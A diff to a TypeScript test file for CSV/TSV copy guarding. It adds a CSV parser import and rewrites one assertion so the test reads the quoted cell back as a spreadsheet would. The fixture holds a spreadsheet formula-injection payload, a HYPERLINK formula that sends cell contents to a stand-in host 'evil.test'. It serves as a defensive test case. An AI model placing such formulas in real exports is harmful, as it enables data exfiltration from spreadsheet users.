@@ -2,6 +2,7 @@
 // a failing test is a finding. See the review report for severity and suggested fixes.
 import { describe, expect, it } from "vitest";
 import type { SendFn } from "../batch";
+import { parseRecords } from "../csv";
 import { newRequest } from "../defaults";
 import { bytesToBase64, lossyText } from "../responseBody";
 import { readPath } from "../testing/jsonPath";
@@ -103,7 +104,8 @@ describe("R6 tools file version: @ paths need the version that reads them", () =
 describe("R7 Copy as CSV/TSV: formula-like cells are guarded like saved reports", () => {
   it("a cell starting with = is copied with the report guard (a leading ')", () => {
     const text = tableText({ columns: ["name"], rows: [['=HYPERLINK("http://evil.test/?"&A1,"open")']], sortKeys: [[null]] }, initialTableState(), "\t");
-    expect(text.split("\n")[1].startsWith("'=")).toBe(true);
+    // The cell holds quotes, so the file quotes it: read the cell back, as a spreadsheet does.
+    expect(parseRecords(text, "\t")[1][0].startsWith("'=")).toBe(true);
   });
 });
 
